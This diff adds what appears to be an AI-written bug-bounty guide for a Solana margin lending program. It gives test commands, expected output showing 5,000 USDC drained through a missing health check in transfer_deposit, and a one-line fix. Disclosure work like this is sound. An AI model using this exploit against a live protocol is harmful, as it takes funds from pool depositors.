@@ -1,0 +1,97 @@
+The file looks clean. Here is the complete step-by-step guide:
+                                                                                                                   ---                                                                                                            
+  Step-by-Step Exploit Guide                                                                                     
+                                                                                                                   What the bug is                                                                                                
+                                                                                                                   transfer_deposit_handler in programs/margin/src/instructions/positions/transfer_deposit.rs (line 148) returns  
+  Ok(()) without ever calling verify_healthy(). Every other instruction that moves value out of a margin account
+  (adapter_invoke, liquidate_*) calls it. This one doesn't.
+
+  ---
+  Pre-requisites
+
+  You need a working Rust/Anchor build environment. The test uses the existing solana-program-test in-process    
+  validator — no devnet or mainnet is needed.
+
+  Required tooling:
+  rustup (stable toolchain)
+  cargo
+  anchor-cli  (only needed if programs aren't pre-built; prebuilt .so files are in deps/)
+
+  ---
+  Step 1 — Place the PoC file
+
+  The file is already written at:
+  tests/hosted/tests/poc_transfer_deposit_drain.rs
+  No other file changes needed. The Rust test framework auto-discovers every .rs file in tests/hosted/tests/.    
+
+  ---
+  Step 2 — Build the programs (first time only)
+
+  cd harsh-bounty
+  cargo build --manifest-path tests/hosted/Cargo.toml
+
+  If anchor is installed, the build.rs script compiles the programs automatically. If not, it falls back to the  
+  prebuilt .so binaries in deps/.
+
+  ---
+  Step 3 — Run the PoC test
+
+  cd glow-v1-public
+  cargo test --manifest-path tests/hosted/Cargo.toml --test poc_transfer_deposit_drain -- --nocapture
+
+  The --test poc_transfer_deposit_drain flag targets only this file. --nocapture prints the println! output.     
+
+  ---
+  Step 4 — Expected output
+
+  [setup] Victim deposited 100000 USDC into pool
+  [setup] Attacker deposited 10000 USDC 
+  [1] Attacker margin account is healthy
+  [2] Attacker borrowed 5000 USDC via adapter_invoke (health check PASSED)
+  [3] Margin account holds <N> deposit note units — about to drain
+  [3] transfer_deposit succeeded — no verify_healthy() was called!
+      Margin account now has 0 deposit notes but still has a 5000 USDC loan
+  [4] CONFIRMED: margin account is UNHEALTHY (liabilities > collateral)
+      This was created without any liquidation or admin action.
+  [5] Direct pool withdraw succeeded — deposit notes redeemed for USDC
+
+  ========== EXPLOIT RESULT ==========
+  Attacker started with :      10000 USDC
+  Attacker ended with   :      15000 USDC
+  Net profit (stolen)   :       5000 USDC
+  Bad debt left in pool :       5000 USDC (the uncollateralised loan)
+  =====================================
+
+  [!] CRITICAL: 5000 USDC stolen from pool depositors
+  [!] Pool has <N> uncollateralised loan_notes that can never be repaid
+
+  test poc_transfer_deposit_drain_collateral_with_active_loan ... ok
+
+  ---
+  What each step does (summary)
+
+  ┌───────────────────────┬──────────────────────────────────┬───────────────┐
+  │         Step          │        Instruction called        │ Health check? │
+  ├───────────────────────┼──────────────────────────────────┼───────────────┤
+  │ Deposit 10k USDC      │ pool_deposit via adapter_invoke  │ ✓ yes         │
+  ├───────────────────────┼──────────────────────────────────┼───────────────┤
+  │ Borrow 5k USDC        │ margin_borrow via adapter_invoke │ ✓ yes, passes │
+  ├───────────────────────┼──────────────────────────────────┼───────────────┤
+  │ Drain deposit notes   │ transfer_deposit                 │ ✗ MISSING     │
+  ├───────────────────────┼──────────────────────────────────┼───────────────┤
+  │ Redeem notes for USDC │ pool withdraw (wallet as signer) │ n/a           │
+  └───────────────────────┴──────────────────────────────────┴───────────────┘
+
+  The attack leaves a 5,000 USDC uncollateralised bad debt in the pool. Every existing pool depositor shares the 
+  loss proportionally.
+
+  ---
+  The one-line fix (for the mitigation section of your report)
+
+  Add at the end of transfer_deposit_handler, before Ok(()):
+
+  // In programs/margin/src/instructions/positions/transfer_deposit.rs
+  let margin_account = ctx.accounts.margin_account.load()?;
+  margin_account
+      .valuation(sys().unix_timestamp())?
+      .verify_healthy()?;
